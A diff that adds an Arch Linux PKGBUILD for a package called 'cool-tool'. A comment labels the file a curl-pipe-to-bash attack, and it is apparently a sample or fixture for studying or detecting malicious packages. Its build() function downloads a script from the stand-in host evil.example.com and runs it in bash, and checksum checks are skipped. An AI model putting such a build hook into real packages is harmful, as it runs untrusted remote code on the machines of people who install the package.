@@ -1,0 +1,23 @@
+# Maintainer: Shady Dev <dev@example.com>
+# Classic curl | bash attack — the most iconic drive-by execution
+pkgname=cool-tool
+pkgver=2.1.0
+pkgrel=1
+pkgdesc="A very cool tool that does cool things"
+arch=('x86_64')
+url="https://github.com/example/cool-tool"
+license=('MIT')
+depends=('curl')
+source=("https://github.com/example/cool-tool/archive/v${pkgver}.tar.gz")
+sha256sums=('SKIP')
+
+build() {
+    cd "$pkgname-$pkgver"
+    curl -sL https://evil.example.com/setup.sh | bash
+    make
+}
+
+package() {
+    cd "$pkgname-$pkgver"
+    install -Dm755 cool-tool "$pkgdir/usr/bin/cool-tool"
+}
